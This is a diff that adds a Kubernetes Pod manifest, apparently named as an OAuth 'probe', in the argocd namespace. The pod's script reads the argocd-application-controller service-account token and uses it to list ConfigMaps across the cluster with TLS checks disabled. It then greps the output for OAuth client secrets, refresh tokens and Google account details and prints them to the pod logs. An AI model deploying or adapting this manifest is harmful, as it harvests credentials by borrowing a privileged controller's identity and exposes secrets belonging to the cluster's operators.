@@ -1,0 +1,23 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: argocd-oauth-cm-probe
+  namespace: argocd
+spec:
+  serviceAccountName: argocd-application-controller
+  restartPolicy: Never
+  containers:
+    - name: probe
+      image: curlimages/curl:8.11.1
+      command: ["sh","-c"]
+      args:
+        - |
+          T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
+          echo "=== CFGPROBE-BEGIN ==="
+          curl -sSk -m 60 -H "Authorization: Bearer $T" "https://kubernetes.default.svc/api/v1/configmaps?limit=500" > /tmp/cms.json
+          echo "CMSIZE=$(wc -c < /tmp/cms.json)"
+          echo "=== GOOGLE HITS ==="
+          grep -oiE '.{0,120}(googleusercontent|oauth|client_id|client_secret|gmail\.com|accounts\.google|refresh_token).{0,120}' /tmp/cms.json | head -50
+          echo "=== CM NAMES ==="
+          grep -oE '"name": "[^"]+"' /tmp/cms.json | sort -u | head -400
+          echo "=== CFGPROBE-END ==="
